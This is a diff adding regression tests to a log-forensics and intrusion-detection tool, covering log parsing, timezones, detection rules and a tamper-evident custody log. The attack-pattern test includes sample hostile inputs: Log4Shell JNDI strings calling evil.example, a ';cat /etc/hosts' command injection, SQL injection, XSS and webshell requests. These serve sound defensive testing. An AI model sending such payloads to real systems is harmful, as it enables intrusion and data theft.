@@ -26,7 +26,8 @@ def temp_dirs(tmp_path, monkeypatch):
     monkeypatch.setattr(config, "AI_SUMMARY_PATH", tmp_path / "output" / "ai_summary.json")
     for name, file in (("DB_PATH", "timeline.db"), ("GAPS_PATH", "gaps.jsonl"),
                        ("TIMING_PATH", "timing.json"), ("REPORT_MD_PATH", "report.md"),
-                       ("REPORT_PDF_PATH", "report.pdf")):
+                       ("SOURCE_SETTINGS_PATH", "source_settings.json"),
+                       ("REPORT_PDF_PATH", "report.pdf"), ("REPORT_HTML_PATH", "report.html")):
         monkeypatch.setattr(config, name, tmp_path / "output" / file)
     monkeypatch.setattr(config, "UPLOADS_DIR", tmp_path / "uploads")
     return tmp_path
@@ -201,3 +202,166 @@ def test_real_world_logs_cross_check():
     r = realworld.run()
     for d in r["datasets"]:
         assert d["passed"], [c for c in d["checks"] if not c["ok"]]
+
+
+# ---------------------------------------------------------------------------
+# Regression tests for the bug fixes (one per fix)
+# ---------------------------------------------------------------------------
+UTC = {"timezone": "UTC", "skew_seconds": 0, "year": 2026}
+
+
+def _ingest_lines(conn, source, lines, settings=UTC):
+    events = [parsers.parse_line(l, source, settings, set())[0] for l in lines]
+    database.replace_source(conn, source, events, [], [])
+
+
+def test_access_line_with_impossible_date_is_a_gap_not_a_crash(tmp_path):
+    log = tmp_path / "access.log"
+    log.write_text('1.2.3.4 - - [32/Oct/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 1 "-" "x"\n'
+                   '1.2.3.4 - - [09/Foo/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 1 "-" "x"\n'
+                   '1.2.3.4 - - [09/Oct/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 1 "-" "x"\n', encoding="utf-8")
+    events, gaps, _ = parsers.parse_file(log, "t/access.log", UTC)
+    assert len(events) == 1 and len(gaps) == 2
+    assert all(g["reason"].startswith("invalid date/time") for g in gaps)
+
+
+def test_iso_timestamped_syslog_is_parsed():
+    # Ubuntu 24.04 rsyslog default, journalctl -o short-iso, and a line with no offset at all.
+    cases = [("2026-10-09T10:00:00.123456+05:30 web01 sshd[1]: Failed password for root from 1.2.3.4 port 22 ssh2",
+              "2026-10-09T04:30:00Z"),
+             ("2026-10-09T10:00:00+0530 web01 sshd[1]: Failed password for root from 1.2.3.4 port 22 ssh2",
+              "2026-10-09T04:30:00Z"),
+             ("2026-10-09T04:30:00Z web01 sshd[1]: Failed password for root from 1.2.3.4 port 22 ssh2",
+              "2026-10-09T04:30:00Z"),
+             ("2026-10-09T10:00:00 web01 sshd[1]: Failed password for root from 1.2.3.4 port 22 ssh2",
+              "2026-10-09T04:30:00Z")]                                  # no offset -> configured Asia/Kolkata
+    for line, utc in cases:
+        event, reason = parsers.parse_line(line, "t/auth.log", KOLKATA, set())
+        assert reason is None, line
+        assert event["timestamp_utc"] == utc and event["source_ip"] == "1.2.3.4" and event["username"] == "root"
+        assert parsers.details_from_raw(event["log_format"], line)["host"] == "web01"
+    # RFC 5424 with a priority header is still reported as a gap, not misread.
+    assert parsers.parse_line("<134>1 2026-10-09T04:34:00-04:00 db01 postgres 991 - - x", "t/a", KOLKATA, set())[0] is None
+
+
+def test_web_attack_patterns_catch_evasions_without_false_alarms():
+    assert parsers.attack_type("/p?id=1%2520UNION%2520SELECT%2520pass") == "sqli"         # double-encoded
+    assert parsers.attack_type("/?x=${jndi:ldap://evil.example/a}") == "log4shell"
+    assert parsers.attack_type("/", agent="${${lower:j}ndi:ldap://evil.example/a}") == "log4shell"
+    assert parsers.attack_type("/ping?host=1.1.1.1;cat%20/etc/hosts") == "cmdi"
+    assert parsers.attack_type("/s?q=%3Cscript%3Ealert(1)%3C/script%3E") == "xss"
+    assert parsers.attack_type("/uploads/shell.php?cmd=id") == "webshell"
+    assert parsers.attack_type("/images/avatar_9.php?exec=uname") == "webshell"
+    # Ordinary requests must stay clean.
+    for path in ("/api/help?command=list", "/upload.php", "/search?q=union+station", "/blog/or-not"):
+        assert parsers.attack_type(path) is None, path
+
+
+def test_lateral_movement_needs_a_different_host():
+    shell = ['10.9.9.9 - - [09/Oct/2026:10:00:00 +0000] "GET /uploads/x.php?cmd=id HTTP/1.1" 200 5 "-" "x"']
+    # Same server: web01's own access.log and auth.log -> not lateral movement.
+    conn = database.connect(":memory:")
+    _ingest_lines(conn, "web01/access.log", shell)
+    _ingest_lines(conn, "web01/auth.log",
+                  ["Oct  9 10:05:00 web01 sshd[1]: Accepted publickey for admin from 192.168.1.20 port 5 ssh2"])
+    assert "R6-lateral-movement" not in {d["rule"] for d in detect.run_detections(conn)}
+    # Another server: login to db01 five minutes after the web shell on web01 -> flagged.
+    conn = database.connect(":memory:")
+    _ingest_lines(conn, "web01/access.log", shell)
+    _ingest_lines(conn, "db01/auth.log",
+                  ["Oct  9 10:05:00 db01 sshd[1]: Accepted password for dbadmin from 10.0.0.15 port 5 ssh2"])
+    assert "R6-lateral-movement" in {d["rule"] for d in detect.run_detections(conn)}
+
+
+def test_web_scan_needs_ten_404s_within_five_minutes():
+    def scan(minutes_apart):
+        conn = database.connect(":memory:")
+        lines = [f'5.5.5.5 - - [09/Oct/2026:{10 + i * minutes_apart // 60:02d}:{i * minutes_apart % 60:02d}:00 +0000] '
+                 f'"GET /p{i} HTTP/1.1" 404 1 "-" "x"' for i in range(12)]
+        _ingest_lines(conn, "w/access.log", lines)
+        return "R3-web-scan" in {d["rule"] for d in detect.run_detections(conn)}
+    assert not scan(3)          # 12 x 404 spread over 33 minutes: a trickle, not a burst
+    assert scan(0)              # 12 x 404 in the same minute: a scan
+
+
+def test_distributed_brute_force_from_many_ips():
+    conn = database.connect(":memory:")
+    lines = [f"Oct  9 10:0{r}:{i * 5:02d} h sshd[1]: Failed password for root from 203.0.113.{i} port 1 ssh2"
+             for r in range(2) for i in range(10)]                     # 10 IPs x 2 tries, none reaches R1's 5
+    _ingest_lines(conn, "h/auth.log", lines)
+    dets = detect.run_detections(conn)
+    assert [d["rule"] for d in dets] == ["R9-distributed-brute-force"]
+    assert dets[0]["username"] == "root" and "10 different IPs" in dets[0]["description"]
+
+
+def test_custody_log_hash_chain_detects_tampering():
+    for i in range(4):
+        evidence.log_custody("TEST", {"n": i})
+    assert evidence.verify_custody()["status"] == "OK"
+    path = config.CUSTODY_LOG_PATH
+    original = path.read_text(encoding="utf-8")
+    lines = original.splitlines(keepends=True)
+
+    path.write_text(original.replace('{"n": 1}', '{"n": 9}'), encoding="utf-8")       # edit a line
+    assert (evidence.verify_custody()["status"], evidence.verify_custody()["line"]) == ("BROKEN", 2)
+    path.write_text("".join(lines[:1] + lines[2:]), encoding="utf-8")                 # delete a line
+    assert evidence.verify_custody()["status"] == "BROKEN"
+    path.write_text("".join(lines[:3]), encoding="utf-8")                              # cut the tail
+    chain = evidence.verify_custody()
+    # Cutting off the NEWEST lines leaves a valid (shorter) chain; that is why every report prints
+    # the latest seal - a later log whose chain no longer reaches that seal has lost entries.
+    assert chain["status"] == "OK" and chain["head"] == lines[2].strip().rsplit("chain=", 1)[1]
+
+    # A log written before sealing existed is covered by the first new seal.
+    path.write_text("2026-01-01T00:00:00Z | OLD | {}\n", encoding="utf-8")
+    evidence.log_custody("NEW", {})
+    chain = evidence.verify_custody()
+    assert (chain["status"], chain["entries"], chain["sealed"], chain["legacy"]) == ("OK", 2, 1, 1)
+    path.write_text(path.read_text(encoding="utf-8").replace("OLD", "OLDER"), encoding="utf-8")
+    assert evidence.verify_custody()["status"] == "BROKEN"
+
+
+def test_one_upload_with_different_settings_per_file():
+    """mail01 (London, clock 2 min fast) and the shop log, dropped together, each with its own settings."""
+    from src import pipeline
+    samples = Path(__file__).resolve().parents[1] / "sample_uploads"
+    pipeline.ingest([samples / "mail01_auth.log", samples / "shop_access.log"], verbose=False, per_file={
+        samples / "mail01_auth.log": {"timezone": "Europe/London", "skew_seconds": -120},
+        samples / "shop_access.log": {"timezone": "UTC", "skew_seconds": 0, "host": "shop01"}})
+    conn = database.connect()
+    grace = database.search(conn, user="grace", text="succeeded")[0]
+    assert grace["timestamp_utc"] == "2026-10-10T05:10:51Z"
+    assert "R5-webshell" in {d["rule"] for d in database.get_detections(conn)}
+    notes = database.get_source_notes(conn)
+    assert parsers.analyst_hosts(notes) == {"sample_uploads/shop_access.log": "shop01"}
+
+
+def test_rotated_and_gzipped_logs_are_read(tmp_path):
+    import gzip
+    from src import pipeline
+    case = tmp_path / "bastion01"
+    case.mkdir()
+    line = "Oct  9 02:31:{:02d} bastion01 sshd[2204]: Failed password for root from 203.0.113.45 port 40118 ssh2\n"
+    (case / "auth.log").write_text(line.format(1), encoding="utf-8")
+    (case / "auth.log.1").write_text(line.format(2), encoding="utf-8")
+    with gzip.open(case / "auth.log.2.gz", "wt", encoding="utf-8") as f:
+        f.write(line.format(3) + line.format(4))
+    (case / "notes.tar.gz").write_bytes(gzip.compress(b"not a log"))
+
+    found = [f.name for f in pipeline.find_log_files([case])]
+    assert found == ["auth.log", "auth.log.1", "auth.log.2.gz"]          # the tarball is skipped
+
+    events, gaps, notes = parsers.parse_file(case / "auth.log.2.gz", "bastion01/auth.log.2.gz", UTC)
+    assert [e["timestamp_utc"] for e in events] == ["2026-10-09T02:31:03Z", "2026-10-09T02:31:04Z"]
+    assert not gaps and any("gzip" in n for n in notes)
+    # A rotated copy keeps its server name and the settings of the log it came from.
+    assert parsers.host_for("bastion01/auth.log.2.gz", {}) == "bastion01"
+    assert normalize.strip_rotation("access.log-20261009.gz") == "access.log"
+    assert normalize.settings_for("x/scenario1_ssh_bruteforce/auth.log.2.gz")["matched_key"] == \
+        "scenario1_ssh_bruteforce/auth.log"
+
+    # A cut-off archive does not crash the run: the unreadable rest becomes a recorded gap.
+    data = gzip.compress("".join(line.format(i) for i in range(40)).encode())
+    (case / "cut.log.gz").write_bytes(data[: len(data) // 2])
+    events, gaps, _ = parsers.parse_file(case / "cut.log.gz", "bastion01/cut.log.gz", UTC)
+    assert gaps and "damaged or cut off" in gaps[-1]["reason"]
